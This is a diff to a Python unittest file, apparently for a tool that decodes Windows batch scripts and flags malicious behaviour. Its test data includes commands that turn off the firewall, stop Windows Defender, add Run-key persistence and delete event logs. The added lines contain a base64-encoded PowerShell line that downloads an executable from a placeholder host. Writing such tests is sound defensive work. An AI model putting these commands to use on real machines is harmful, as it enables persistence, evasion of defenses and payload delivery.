@@ -243,6 +243,9 @@ class Steps(unittest.TestCase):
                      "taskkill /f /im calc.exe\nattrib +h +s note.txt\nnetsh advfirewall set allprofiles state off\n")
         self.assertIn(("persist", f"{RUN_KEY}\\Note = {HOME}\\AppData\\Roaming\\note.exe"), done(found))
         self.assertIn(("end-process", "service WinDefend"), done(found))
+        code = "iwr http://example.org/later -OutFile a.exe"
+        stored = read(f'@echo off\nreg add {RUN_KEY} /v Note /d "powershell -enc {base64.b64encode(code.encode("utf-16-le")).decode()}" /f\n')
+        self.assertEqual([text.strip() for text in layers(stored).values()], [code])
         self.assertIn(("delete", "the Windows event log System"), done(found))
         self.assertIn(("end-process", "calc.exe"), done(found))
         self.assertIn("It creates a user account.", found.notes)
